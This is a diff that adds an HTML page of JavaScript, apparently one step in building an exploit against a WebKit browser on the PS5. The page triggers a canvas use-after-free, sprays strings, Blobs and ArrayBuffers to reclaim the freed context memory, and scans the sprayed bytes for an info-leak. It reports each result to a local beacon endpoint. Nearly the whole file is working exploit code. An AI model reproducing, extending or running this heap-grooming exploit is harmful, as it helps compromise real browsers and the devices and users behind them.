@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V933 - is the freed context IsoHeap or plain FastMalloc?</title>
+<style>
+  body { background:#0b0e14; color:#d7e0ea; font-family:ui-monospace,Menlo,monospace; padding:14px; }
+  h1 { color:#58a6ff; font-size:15px; margin:0 0 6px; }
+  p  { color:#8b949e; font-size:12px; margin:4px 0 10px; line-height:1.6; }
+  pre { font-size:12px; white-space:pre-wrap; }
+  code { color:#c9d1d9; background:#21262d; padding:1px 5px; border-radius:4px; }
+  .key { border-left:3px solid #3fb950; padding-left:8px; }
+</style>
+</head>
+<body>
+<h1>V933 - FastMalloc reclaim test (the info-leak door)</h1>
+
+<p class="key">
+<b>Why this matters:</b> V926B-V932B proved a live alias, but every canvas API is a read/write of
+<i>typed</i> state - none of them exposes raw bytes, so the alias alone cannot leak. The only way
+out is to reclaim the freed 768B context with an allocation whose <b>raw bytes we can read back</b>.
+An ArrayBuffer failed (V925), but ArrayBuffers live in the JSC/Gigacage heap, not WTF FastMalloc.
+</p>
+<p>
+<code>WTF_MAKE_ISO_ALLOCATED</code> expands to a plain <code>WTF_MAKE_FAST_ALLOCATED</code> whenever
+<code>USE(ISO_MALLOC)</code> is off (IsoMalloc.h). We do not know the PS5 build flags. This probe
+answers it with a single measurement:
+</p>
+<p>
+<b>1.</b> trigger the canvas UAF, &nbsp;<b>2.</b> spray <b>WTF-allocated byte containers</b>
+(8-bit StringImpls, 16-bit StringImpls, Blob/SharedBuffer vectors) with lengths spread over
+500..1200 so every bmalloc size class is covered, &nbsp;<b>3.</b> call the <b>write-only</b> canary
+<code>innerCtx.save()</code> = inline <code>++m_unrealizedSaveCount</code>, &nbsp;<b>4.</b> scan every
+sprayed byte for the one word the canary incremented and report its offset.
+</p>
+<p>
+Hit = the freed class <b>is</b> plain FastMalloc (IsoHeap off) -> we own the slot as readable bytes
+and can forge the object. Miss/crash = IsoHeap is on (or a different size class); we then know the
+canvas bug cannot be exploited this way and must pivot.
+</p>
+<p>
+Controls: <code>ctx300-save</code> must survive (same-class reclaim), <code>ab-mixed-save</code> is
+expected to miss/crash (JSC heap). Walk with <code>?op=auto</code>; a crash advances the case.
+<a href="?reset=1">reset</a> first.
+</p>
+
+<pre id="out">starting...</pre>
+<script>
+'use strict';
+
+var SEEK = location.pathname;
+var RUN = 'r' + Date.now().toString(36) + '-' + Math.random().toString(36).slice(2, 7);
+
+/* every class is covered: 8-bit inline (20+L), 8-bit owned (L), 16-bit (20+2L) */
+var CASES = [
+  'str-mixed-diag',   /* no save: prove spray+scan is clean */
+  'str-mixed-save',   /* 3000 x 8-bit strings, L = 500..1199 */
+  'str-mixed-hi',     /* 8000 x 8-bit strings */
+  'u16-mixed-save',   /* 3000 x 16-bit strings, L = 240..599 */
+  'blob-mixed-save',  /* 2000 x Blob vectors, size 500..1199, 0x41 bytes */
+  'ab-mixed-save',    /* 2000 x ArrayBuffer, size 500..1199 - control (expected miss) */
+  'ctx300-save',      /* control: 300 real 2d contexts, marker, must survive */
+  'str748-save'       /* 4000 strings, all L = 748 (20+748 = 768 exactly) */
+];
+
+function lsGet(k) { try { return window.localStorage.getItem('v933_' + k); } catch (e) { return null; } }
+function lsSet(k, v) { try { window.localStorage.setItem('v933_' + k, String(v)); } catch (e) {} }
+function lsDel(k) { try { window.localStorage.removeItem('v933_' + k); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V933-' + tag + '?d=' +
+          encodeURIComponent(String(body == null ? '' : body).slice(0, 480)) +
+          '&run=' + encodeURIComponent(RUN) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); }
+  catch (e) { try { var i = new Image(); i.src = u; } catch (e2) {} }
+}
+
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function errOf(e) { return e ? String(e.name || 'Error') + ':' + String(e.message || '').slice(0, 70) : 'none'; }
+
+/* ---------- UAF trigger: V573/V926B shape, 32 saves ---------- */
+var innerCtx = null;
+function trigger() {
+  var c = document.createElement('canvas');
+  c.width = 1; c.height = 1;
+  var d = {};
+  Object.defineProperty(d, 'alpha', { get: function () {
+    var ctx = c.getContext('2d');
+    innerCtx = ctx;
+    for (var s = 0; s < 32; s++) ctx.save();
+    ctx.lineWidth = 1.0;
+    return true;
+  } });
+  try { c.getContext('bitmaprenderer', d); } catch (e) { bks('TRIG-ERR', errOf(e)); }
+  return c;
+}
+
+/* ---------- sprays: raw WTF byte containers ---------- */
+function mk8(n)  { var s = new Array(n + 1).join('A');  try { s.charCodeAt(0); } catch (e) {} return s; }
+function mk16(n) { var s = new Array(n + 1).join('\u1234'); try { s.charCodeAt(0); } catch (e) {} return s; }
+
+function spray8(count) {
+  var a = [], i, n;
+  for (i = 0; i < count; i++) { n = 500 + ((i * 131) % 700); a.push(mk8(n)); }
+  return a;
+}
+function spray8fixed(count, n) {
+  var a = [], i; for (i = 0; i < count; i++) a.push(mk8(n)); return a;
+}
+function spray16(count) {
+  var a = [], i, n;
+  for (i = 0; i < count; i++) { n = 240 + ((i * 131) % 360); a.push(mk16(n)); }
+  return a;
+}
+
+/* scan a sprayed string set for a byte that is not our fill (0x41 / 0x1234) */
+function scan8(strs) {
+  var i, j, n, s, v;
+  for (i = 0; i < strs.length; i++) {
+    s = strs[i]; n = s.length;
+    for (j = 0; j < n; j++) {
+      v = s.charCodeAt(j);
+      if (v !== 65) {
+        return { i: i, j: j, len: n, after: v,
+                 off_inline: j + 20, off_owned: j };
+      }
+    }
+  }
+  return null;
+}
+function scan16(strs) {
+  var i, j, n, s, v;
+  for (i = 0; i < strs.length; i++) {
+    s = strs[i]; n = s.length;
+    for (j = 0; j < n; j++) {
+      v = s.charCodeAt(j);
+      if (v !== 0x1234) {
+        return { i: i, j: j, len: n, after: v,
+                 off_inline: j * 2 + 20, off_owned: j * 2 };
+      }
+    }
+  }
+  return null;
+}
+
+function nextCase(ms) {
+  setTimeout(function () { location.href = SEEK + '?op=auto&r=' + Date.now(); }, ms);
+}
+
+/* ---------- cases ---------- */
+var PENDING = 0;
+
+function runCase(id) {
+  bks('BOOT', id + ',run=' + RUN);
+  say('case: ' + id);
+
+  trigger();
+  bks('PRE', id + ':ctx=' + !!innerCtx);
+  if (!innerCtx) { bks('ERR', id + ':no-ctx'); return; }
+
+  var doSave = (id.indexOf('diag') < 0);
+  var i;
+
+  if (id === 'str-mixed-diag' || id === 'str-mixed-save' || id === 'str-mixed-hi' || id === 'str748-save') {
+    var n = (id === 'str-mixed-hi') ? 8000 : (id === 'str748-save' ? 4000 : 3000);
+    var strs = (id === 'str748-save') ? spray8fixed(n, 748) : spray8(n);
+    bks('SPRAY', id + ':n=' + strs.length + ',k=8bit');
+
+    if (doSave) {
+      var se = 'none';
+      try { innerCtx.save(); } catch (e) { se = errOf(e); }
+      bks('SAVE', id + ':survived=1,err=' + se);
+      say('save -> ' + se);
+    }
+    var hit = scan8(strs);
+    if (hit) bks('HIT', id + ':i=' + hit.i + ',len=' + hit.len + ',j=' + hit.j +
+                              ',after=' + hit.after + ',offI=' + hit.off_inline + ',offO=' + hit.off_owned);
+    else bks('MISS', id + ':n=' + strs.length);
+    say('scan -> ' + (hit ? ('HIT ' + hit.j + ' len=' + hit.len) : 'MISS'));
+    nextCase(700);
+    return;
+  }
+
+  if (id === 'u16-mixed-save') {
+    var u = spray16(3000);
+    bks('SPRAY', id + ':n=' + u.length + ',k=16bit');
+    var se2 = 'none';
+    try { innerCtx.save(); } catch (e2) { se2 = errOf(e2); }
+    bks('SAVE', id + ':survived=1,err=' + se2);
+    var h2 = scan16(u);
+    if (h2) bks('HIT', id + ':i=' + h2.i + ',len=' + h2.len + ',j=' + h2.j +
+                          ',after=0x' + h2.after.toString(16) + ',offI=' + h2.off_inline + ',offO=' + h2.off_owned);
+    else bks('MISS', id + ':n=' + u.length);
+    nextCase(700);
+    return;
+  }
+
+  if (id === 'blob-mixed-save') {
+    var blobs = [], sizes = [];
+    for (i = 0; i < 2000; i++) {
+      var bn = 500 + ((i * 131) % 700);
+      sizes.push(bn);
+      var u8 = new Uint8Array(bn); u8.fill(0x41);
+      blobs.push(new Blob([u8]));
+    }
+    bks('SPRAY', id + ':n=' + blobs.length + ',k=blob');
+    var se3 = 'none';
+    try { innerCtx.save(); } catch (e3) { se3 = errOf(e3); }
+    bks('SAVE', id + ':survived=1,err=' + se3);
+
+    PENDING = 1;
+    Promise.all(blobs.map(function (b) { return b.arrayBuffer(); })).then(function (bufs) {
+      var hit = null, k, j, arr;
+      for (k = 0; k < bufs.length && !hit; k++) {
+        arr = new Uint8Array(bufs[k]);
+        for (j = 0; j < arr.length; j++) {
+          if (arr[j] !== 0x41) { hit = { i: k, len: arr.length, j: j, after: arr[j] }; break; }
+        }
+      }
+      if (hit) bks('HIT', id + ':i=' + hit.i + ',len=' + hit.len + ',j=' + hit.j + ',after=' + hit.after);
+      else bks('MISS', id + ':n=' + bufs.length);
+      say('blob scan -> ' + (hit ? ('HIT ' + hit.j + ' len=' + hit.len) : 'MISS'));
+      PENDING = 0;
+      nextCase(900);
+    }).catch(function (e) {
+      bks('ERR', id + ':read=' + errOf(e));
+      PENDING = 0; nextCase(900);
+    });
+    return;
+  }
+
+  if (id === 'ab-mixed-save') {
+    var abs = [], views = [], an;
+    for (i = 0; i < 2000; i++) {
+      an = 500 + ((i * 131) % 700);
+      var ab = new ArrayBuffer(an);
+      abs.push(ab); views.push(new Uint8Array(ab));
+    }
+    bks('SPRAY', id + ':n=' + abs.length + ',k=ab');
+    var se4 = 'none';
+    try { innerCtx.save(); } catch (e4) { se4 = errOf(e4); }
+    bks('SAVE', id + ':survived=1,err=' + se4);
+    var h4 = null, k4, j4;
+    for (k4 = 0; k4 < views.length && !h4; k4++) {
+      for (j4 = 0; j4 < views[k4].length; j4++) {
+        if (views[k4][j4] !== 0) { h4 = { i: k4, len: views[k4].length, j: j4, after: views[k4][j4] }; break; }
+      }
+    }
+    if (h4) bks('HIT', id + ':i=' + h4.i + ',len=' + h4.len + ',j=' + h4.j + ',after=' + h4.after);
+    else bks('MISS', id + ':n=' + views.length);
+    nextCase(700);
+    return;
+  }
+
+  if (id === 'ctx300-save') {
+    var keep = [], ctxs = [], made = 0;
+    for (i = 0; i < 300; i++) {
+      var cc = document.createElement('canvas'); cc.width = 1; cc.height = 1;
+      var cx = cc.getContext('2d');
+      if (cx) { try { cx.lineWidth = 7777.77; } catch (e) {} keep.push(cc); ctxs.push(cx); made++; }
+    }
+    bks('SPRAY', id + ':n=' + made + ',k=ctx');
+    var lw = null, le = 'none';
+    try { lw = innerCtx.lineWidth; } catch (e5) { le = errOf(e5); }
+    bks('READ', id + ':lw=' + lw + ',err=' + le);
+    var se5 = 'none';
+    try { innerCtx.save(); } catch (e6) { se5 = errOf(e6); }
+    bks('SAVE', id + ':survived=1,err=' + se5 + ',lw=' + lw);
+    nextCase(700);
+    return;
+  }
+
+  bks('ERR', id + ':unknown-case');
+}
+
+/* ---------- main ---------- */
+function main() {
+  var q = location.search;
+
+  if (q.indexOf('reset=1') >= 0) {
+    lsDel('idx');
+    bks('RESET', 'cleared');
+    say('cleared - reopen ?op=auto');
+    return;
+  }
+
+  var cur = null;
+  var m = /[?&]case=([a-z0-9-]+)/.exec(q);
+  if (m) cur = m[1];
+  if (!cur) {
+    var idx = parseInt(lsGet('idx') || '0', 10);
+    if (idx >= CASES.length) { bks('ALLDONE', 'cases=' + CASES.length); say('all cases done - reset to rerun'); return; }
+    cur = CASES[idx];
+    lsSet('idx', idx + 1);
+  }
+
+  runCase(cur);
+}
+
+try { main(); }
+catch (e) { bks('FATAL', String(e && (e.message || e)).slice(0, 200)); say('FATAL ' + e); }
+</script>
+</body>
+</html>
